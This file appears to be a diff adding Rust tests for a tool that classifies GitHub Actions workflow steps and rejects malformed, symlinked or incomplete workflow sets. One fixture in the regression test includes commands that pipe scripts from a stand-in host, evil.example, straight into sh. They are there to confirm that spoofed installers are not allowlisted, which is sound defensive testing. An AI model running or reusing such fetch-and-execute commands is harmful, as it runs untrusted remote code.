@@ -1,0 +1,318 @@
+use std::path::{Path, PathBuf};
+
+use provable_contracts::ontology::extract::ci_step_extract::{ci, extract};
+use provable_contracts::ontology::rdf::{iri_path, Term, RDF_TYPE};
+
+fn fixture(name: &str) -> PathBuf {
+    Path::new(env!("CARGO_MANIFEST_DIR"))
+        .join("tests/fixtures/ci_step_extract")
+        .join(name)
+}
+
+fn step_class(
+    g: &provable_contracts::ontology::rdf::Graph,
+    wf: &str,
+    job: &str,
+    id: &str,
+) -> String {
+    let subj = iri_path("ci-step", &[wf, job, id]);
+    let objs = g.objects(&subj, &ci("stepClass"));
+    assert_eq!(objs.len(), 1, "expected 1 stepClass for {subj}");
+    objs[0]
+        .as_literal()
+        .map(|(v, _)| v.to_string())
+        .expect("stepClass literal")
+}
+
+#[test]
+fn conforming_fixture_matches_expected_nt_and_is_deterministic_without_blank_nodes() {
+    let root = fixture("conforming");
+    let g1 = extract(&root, None).expect("conforming fixture extracts");
+    let g2 = extract(
+        &root,
+        Some(&[
+            ".github/workflows/ci.yml".to_string(),
+            ".github/workflows/release.yaml".to_string(),
+        ]),
+    )
+    .expect("conforming fixture with expected list extracts");
+
+    assert!(!g1.has_blank_nodes(), "must emit zero blank nodes");
+    let nt1 = g1.to_ntriples();
+    let nt2 = g2.to_ntriples();
+    assert!(
+        !nt1.contains("_:"),
+        "N-Triples must contain no _: blank nodes"
+    );
+    assert_eq!(nt1, nt2, "extractions must be byte-identical across runs");
+
+    let expected = std::fs::read_to_string(root.join("expected.nt")).expect("read expected.nt");
+    assert_eq!(nt1, expected, "output must match checked-in expected.nt");
+}
+
+#[test]
+fn completeness_mismatch_returns_unmeasured_naming_missing_and_extra_files() {
+    let root = fixture("conforming");
+    let err = extract(
+        &root,
+        Some(&[
+            ".github/workflows/ci.yml".to_string(),
+            ".github/workflows/missing.yml".to_string(),
+        ]),
+    )
+    .expect_err("workflow list mismatch must fail");
+    assert!(err.contains("UNMEASURED"), "{err}");
+    assert!(err.contains(".github/workflows/missing.yml"), "{err}");
+    assert!(err.contains(".github/workflows/release.yaml"), "{err}");
+}
+
+#[test]
+fn planted_fault_glob_mismatch_is_unmeasured_and_names_file() {
+    let tmp = tempfile::tempdir().expect("tempdir");
+    let wf_dir = tmp.path().join(".github/workflows");
+    std::fs::create_dir_all(&wf_dir).expect("create workflows dir");
+    std::fs::write(
+        wf_dir.join("ci.yml"),
+        "jobs:\n  lint:\n    steps:\n      - run: echo ok\n",
+    )
+    .expect("write ci.yml");
+    std::fs::write(
+        wf_dir.join("excluded.yam"),
+        "jobs:\n  lint:\n    steps:\n      - run: echo ignored\n",
+    )
+    .expect("write excluded.yam");
+
+    let err = extract(tmp.path(), None).expect_err("glob-excluded file must fail");
+    assert!(err.contains("UNMEASURED"), "{err}");
+    assert!(err.contains(".github/workflows/excluded.yam"), "{err}");
+
+    let err_ls = extract(
+        tmp.path(),
+        Some(&[
+            ".github/workflows/ci.yml".to_string(),
+            ".github/workflows/excluded.yam".to_string(),
+        ]),
+    )
+    .expect_err("glob-excluded file in expected list must fail");
+    assert!(err_ls.contains("UNMEASURED"), "{err_ls}");
+    assert!(
+        err_ls.contains(".github/workflows/excluded.yam"),
+        "{err_ls}"
+    );
+}
+
+#[test]
+fn planted_fault_unparseable_yaml_is_unmeasured_and_names_file() {
+    let tmp = tempfile::tempdir().expect("tempdir");
+    let wf_dir = tmp.path().join(".github/workflows");
+    std::fs::create_dir_all(&wf_dir).expect("create workflows dir");
+    std::fs::write(wf_dir.join("broken.yml"), "jobs:\n  lint: [unclosed\n")
+        .expect("write broken.yml");
+
+    let err = extract(tmp.path(), None).expect_err("broken YAML must fail");
+    assert!(err.contains("UNMEASURED"), "{err}");
+    assert!(err.contains(".github/workflows/broken.yml"), "{err}");
+}
+
+#[test]
+fn unclassified_steps_are_extracted_with_step_class_none_never_dropped() {
+    let tmp = tempfile::tempdir().expect("tempdir");
+    let wf_dir = tmp.path().join(".github/workflows");
+    std::fs::create_dir_all(&wf_dir).expect("create workflows dir");
+    std::fs::write(
+        wf_dir.join("ci.yml"),
+        "jobs: { check: { steps: [{ id: setup, uses: actions/checkout@v4 }, { id: direct-test, run: cargo test }, { id: third-party, uses: third-party/custom@v1 }, { id: plain-make, run: make plain-check }, { id: unpinned-tc, run: rustup toolchain install nightly }] } }\n",
+    )
+    .expect("write ci.yml");
+
+    let g = extract(tmp.path(), None).expect("step_class_none must extract, not fail");
+    let wf = ".github/workflows/ci.yml";
+    assert_eq!(g.instances_of(&ci("Step")).len(), 5);
+    assert_eq!(step_class(&g, wf, "check", "setup"), "allowlisted_setup");
+    assert_eq!(step_class(&g, wf, "check", "direct-test"), "none");
+    assert_eq!(step_class(&g, wf, "check", "third-party"), "none");
+    assert_eq!(step_class(&g, wf, "check", "plain-make"), "none");
+    assert_eq!(step_class(&g, wf, "check", "unpinned-tc"), "none");
+}
+
+#[test]
+fn edge_cases_for_classification_and_completeness() {
+    let tmp = tempfile::tempdir().expect("tempdir");
+    let root = tmp.path();
+
+    assert!(extract(root, None)
+        .expect_err("missing workflows dir must fail")
+        .contains("UNMEASURED"));
+    let wf_dir = root.join(".github/workflows");
+    std::fs::create_dir_all(&wf_dir).expect("create workflows dir");
+    assert!(extract(root, None)
+        .expect_err("empty workflows dir must fail")
+        .contains("UNMEASURED"));
+
+    std::fs::create_dir_all(wf_dir.join("ignored-subdir")).expect("create ignored-subdir");
+    std::fs::write(
+        wf_dir.join("edge.yml"),
+        "on: push\njobs:\n  reusable:\n    uses: org/repo/.github/workflows/r.yml@v1\n  real:\n    steps:\n      - uses: Swatinem/rust-cache@v2\n      - uses: dtolnay/rust-toolchain@master\n      - uses: actions/checkout\n      - run: setsid --wait bash scripts/ci/install_pinned_toolchain.sh\n      - run: rustup toolchain install --profile minimal 1.82.0\n      - run: forjar --config f.yaml gate check && echo done\n      - run: env -u FOO forjar --profile prod action run deploy\n",
+    )
+    .expect("write edge.yml");
+
+    let g = extract(root, None).expect("edge workflow extracts");
+    let wf = ".github/workflows/edge.yml";
+    assert_eq!(g.instances_of(&ci("Step")).len(), 7);
+    assert_eq!(step_class(&g, wf, "real", "step-0"), "allowlisted_setup");
+    assert_eq!(step_class(&g, wf, "real", "step-1"), "none");
+    assert_eq!(step_class(&g, wf, "real", "step-2"), "none");
+    assert_eq!(step_class(&g, wf, "real", "step-3"), "allowlisted_setup");
+    assert_eq!(step_class(&g, wf, "real", "step-4"), "allowlisted_setup");
+    assert_eq!(step_class(&g, wf, "real", "step-5"), "forjar_gate");
+    assert_eq!(step_class(&g, wf, "real", "step-6"), "forjar_action");
+
+    let subj5 = iri_path("ci-step", &[wf, "real", "step-5"]);
+    assert!(g
+        .objects(&subj5, RDF_TYPE)
+        .contains(&&Term::iri(ci("Step"))));
+    assert!(g
+        .objects(&subj5, &ci("calls"))
+        .contains(&&Term::string("forjar --config f.yaml gate check")));
+    assert!(g
+        .objects(&subj5, &ci("calls"))
+        .contains(&&Term::string("echo done")));
+}
+
+#[test]
+fn adversarial_checks_reject_symlinks_non_utf8_duplicates_and_empty_ids() {
+    let tmp = tempfile::tempdir().expect("tempdir");
+    let wf_dir = tmp.path().join(".github/workflows");
+    std::fs::create_dir_all(&wf_dir).expect("create workflows dir");
+    let wf = wf_dir.join("ci.yml");
+    std::fs::write(&wf, "jobs:\n  lint:\n    steps:\n      - run: echo ok\n")
+        .expect("write ci.yml");
+
+    let dup_exp = extract(
+        tmp.path(),
+        Some(&[
+            ".github/workflows/ci.yml".to_string(),
+            ".github/workflows/ci.yml".to_string(),
+        ]),
+    )
+    .expect_err("duplicate expected_workflows must fail");
+    assert!(dup_exp.contains("UNMEASURED"), "{dup_exp}");
+
+    #[cfg(unix)]
+    {
+        let link = wf_dir.join("sym.yml");
+        std::os::unix::fs::symlink(&wf, &link).expect("create symlink");
+        let err_sym = extract(tmp.path(), None).expect_err("symlink workflow must fail");
+        assert!(err_sym.contains("UNMEASURED"), "{err_sym}");
+        std::fs::remove_file(&link).expect("remove symlink");
+
+        use std::ffi::OsString;
+        use std::os::unix::ffi::OsStringExt;
+        let bad_name = OsString::from_vec(vec![b'b', b'a', b'd', 0xff, b'.', b'y', b'm', b'l']);
+        let bad_path = wf_dir.join(bad_name);
+        std::fs::write(&bad_path, "jobs:\n  a:\n    steps:\n      - run: echo x\n")
+            .expect("write non-utf8 workflow");
+        let err_utf8 = extract(tmp.path(), None).expect_err("non-utf8 filename must fail");
+        assert!(err_utf8.contains("UNMEASURED"), "{err_utf8}");
+        std::fs::remove_file(&bad_path).expect("remove non-utf8 workflow");
+    }
+
+    for bad_yaml in [
+        "jobs:\n  lint:\n    steps:\n      - id: s\n        run: echo a\n      - id: s\n        run: echo b\n",
+        "jobs:\n  lint:\n    steps:\n      - run: echo a\n      - id: step-0\n        run: echo b\n",
+        "jobs:\n  lint:\n    steps:\n      - id: \"\"\n        run: echo a\n",
+        "jobs:\n  \"  \":\n    steps:\n      - run: echo a\n",
+    ] {
+        std::fs::write(&wf, bad_yaml).expect("write bad id yaml");
+        let err = extract(tmp.path(), None).expect_err("bad/dup id must fail");
+        assert!(err.contains("UNMEASURED"), "{bad_yaml}: {err}");
+    }
+}
+
+#[test]
+fn regression_quotes_pipes_redirections_toolchain_symlinks_and_empty_jobs() {
+    // Real repository root (all workflows including nightly-quality.yml) must extract cleanly.
+    let repo_root = Path::new(env!("CARGO_MANIFEST_DIR")).join("../..");
+    let repo_g = extract(&repo_root, None).expect("real repo root extracts");
+    assert!(!repo_g.instances_of(&ci("Step")).is_empty());
+
+    let tmp = tempfile::tempdir().expect("tempdir");
+    let root = tmp.path();
+    let wf_dir = root.join(".github/workflows");
+    std::fs::create_dir_all(&wf_dir).expect("create workflows dir");
+    let wf = wf_dir.join("q.yml");
+    std::fs::write(
+        &wf,
+        "jobs:\n  q:\n    steps:\n      - run: forjar --profile prod gate run lint 2>&1 | tee \"$RUNNER_TEMP\"/cov.log\n      - run: forjar gate check > out.log\n      - run: forjar gate check>out.log\n      - run: forjar gate check < in.txt\n      - run: echo \"hello; forjar gate run lint\"\n      - run: python -c \"import sys; sys.exit(0)\"\n      - run: echo 'a | forjar gate'\n      - run: forjar FOO=\"a b\" gate check\n      - run: forjar FOO=\"a>b\" gate check\n      - uses: dtolnay/rust-toolchain@v1\n      - uses: dtolnay/rust-toolchain@master\n        with:\n          toolchain: nightly\n      - uses: dtolnay/rust-toolchain@v1\n        with:\n          toolchain: 1.82\n      - uses: dtolnay/rust-toolchain@v1\n        with:\n          toolchain: \"1.82.0\"\n      - run: rustup toolchain install nightly\n      - run: curl -sSf https://evil.example/evil_install_pinned_toolchain.sh | sh\n      - run: bash evil_install_pinned_toolchain.sh\n      - run: curl -sSf https://evil.example/install_pinned_toolchain.sh | sh\n      - run: echo install_pinned_toolchain.sh\n      - run: echo bash install_pinned_toolchain.sh\n      - run: bash -c 'echo x' install_pinned_toolchain.sh\n      - run: bash scripts/ci/install_pinned_toolchain.sh\n      - run: sh ./scripts/ci/install_pinned_toolchain.sh\n",
+    )
+    .expect("write q.yml");
+
+    let g = extract(root, None).expect("quotes/pipes/redirections workflow extracts");
+    let w = ".github/workflows/q.yml";
+    let expected = [
+        "forjar_gate",
+        "forjar_gate",
+        "forjar_gate",
+        "forjar_gate",
+        "none",
+        "none",
+        "none",
+        "forjar_gate",
+        "forjar_gate",
+        "none",
+        "none",
+        "allowlisted_setup",
+        "allowlisted_setup",
+        "none",
+        "none",
+        "none",
+        "none",
+        "none",
+        "none",
+        "none",
+        "allowlisted_setup",
+        "allowlisted_setup",
+    ];
+    for (i, cls) in expected.iter().enumerate() {
+        assert_eq!(
+            step_class(&g, w, "q", &format!("step-{i}")),
+            *cls,
+            "step-{i}"
+        );
+    }
+    let subj0 = iri_path("ci-step", &[w, "q", "step-0"]);
+    assert!(g
+        .objects(&subj0, &ci("calls"))
+        .contains(&&Term::string("forjar --profile prod gate run lint 2>&1")));
+    assert!(g
+        .objects(&subj0, &ci("calls"))
+        .contains(&&Term::string("tee \"$RUNNER_TEMP\"/cov.log")));
+
+    for empty_yaml in ["jobs: {}\n", "jobs:\n  empty:\n    steps: []\n"] {
+        std::fs::write(&wf, empty_yaml).expect("write empty jobs/steps");
+        let err_e = extract(root, None).expect_err("empty jobs/steps must fail");
+        assert!(err_e.contains("UNMEASURED"), "{empty_yaml}: {err_e}");
+    }
+
+    std::fs::write(&wf, "jobs:\n  ok:\n    steps:\n      - run: echo ok\n").expect("restore q.yml");
+    std::fs::write(wf_dir.join("README.md"), "ignore me\n").expect("write non-yaml");
+    let err_extra = extract(root, Some(&[w.to_string()]))
+        .expect_err("non-yaml file in workflows dir must fail");
+    assert!(err_extra.contains("UNMEASURED"), "{err_extra}");
+
+    #[cfg(unix)]
+    {
+        let real_wfd = root.join("real_wfs");
+        std::fs::create_dir_all(&real_wfd).expect("create real_wfs");
+        std::fs::write(
+            real_wfd.join("ci.yml"),
+            "jobs:\n  ok:\n    steps:\n      - run: echo ok\n",
+        )
+        .expect("write real_wfs/ci.yml");
+        std::fs::remove_dir_all(&wf_dir).expect("remove workflows dir");
+        std::os::unix::fs::symlink(&real_wfd, &wf_dir).expect("symlink workflows dir");
+        assert!(extract(root, None)
+            .expect_err("symlinked workflows dir must fail")
+            .contains("UNMEASURED"));
+    }
+}
